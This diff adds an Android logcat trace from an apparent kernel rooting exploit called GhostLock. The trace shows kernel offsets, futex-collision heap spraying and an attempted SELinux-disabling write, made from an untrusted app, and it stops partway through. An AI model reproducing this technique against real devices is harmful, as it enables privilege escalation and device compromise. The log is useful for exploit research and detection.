@@ -1,0 +1,50 @@
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] cpu pair: main=0 consumer=1
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] runtime home=/data/user_de/0/io.github.ghostlock.dace/files sock=/data/user_de/0/io.github.ghostlock.dace/files/glroot.sock su=/data/user_de/0/io.github.ghostlock.dace/files/su
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] runtime home=/data/user_de/0/io.github.ghostlock.dace/files script=/data/user_de/0/io.github.ghostlock.dace/files/.ghostlock_root.sh
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] [settle] churn metric = memfree-kB/s
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] [settle] waiting for <=2048 memfree-kB/s for 3 consecutive samples (min 3000ms, cap 60000ms, window 5000ms)
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] [settle] +5.0s memfree-kB/s=2615 calm<=2048 quiet=0/3
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] [settle] +10.0s memfree-kB/s=152 calm<=2048 quiet=1/3
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] [settle] +15.0s memfree-kB/s=149 calm<=2048 quiet=2/3
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] [settle] +20.0s memfree-kB/s=52 calm<=2048 quiet=3/3
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [+] [settle] firing: memfree-kB/s=52 (calm<=2048) after 20000ms, 4 samples
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [-] current task leak failed; forged waiter keeps init_task
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [*] no external offsets match at /data/user_de/0/io.github.ghostlock.dace/files/offsets.json
+10-04 15:44:46.706  2636  2636 I GhostLock: PL| [+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [*] soc: qcom/other; kernel_phys_load=0x40000000
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [*] iomem cache: no usable dump, keeping the built-in geometry
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [+] startup context pid=3067 uid=10089 euid=10089 gid=10089 egid=10089 boot_ms=797881 attr=u:r:untrusted_app:s0:c89,c256,c512,c768 enforce=unreadable
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [+] startup limits pid=3067 NoNewPrivs=0 Seccomp=2 Seccomp_filters=1
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [+] build config pid=3067 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [+] p0 profile pid=3067 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [+] state pid=3067 ce=locked procs=2 memfree=198448 kB memavail=1016396 kB swapfree=1572860 kB zone_free=0 zone_managed=0 pcp_sum=0 pcp_max=0 batch=0 high=0 mm_struct=?0/0/0 alloc_pages_per_s=0
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [+] mm slab order=2 source=offsets entry slab=16384 bytes
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.707  2636  2636 I GhostLock: PL| [-] perf_event_open failed errno=13
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [-] owner pool: nothing leaked -- falling back to init_task
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] owner pool: 1 tasks
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*]   owner[0]=0xffffff8002bc26c0
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] main thread running on cpu=0
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [T+0ms] exploit start
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [-] SELinux enforce unreadable; assuming enforcing and running W1
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [T+0ms] pre-W1 drain
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] W1 payload: child-node (stores base+0x100)
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] W1: SELinux attempt 1/3
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [T+237ms]   heap spray start
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +512ms
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [spray] finding futex collisions... +1161ms
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [spray] early collision screen 13/3 at 37%
+10-04 15:44:46.708  2636  2636 I GhostLock: PL| [*] [spray] futex collisions found +2555ms
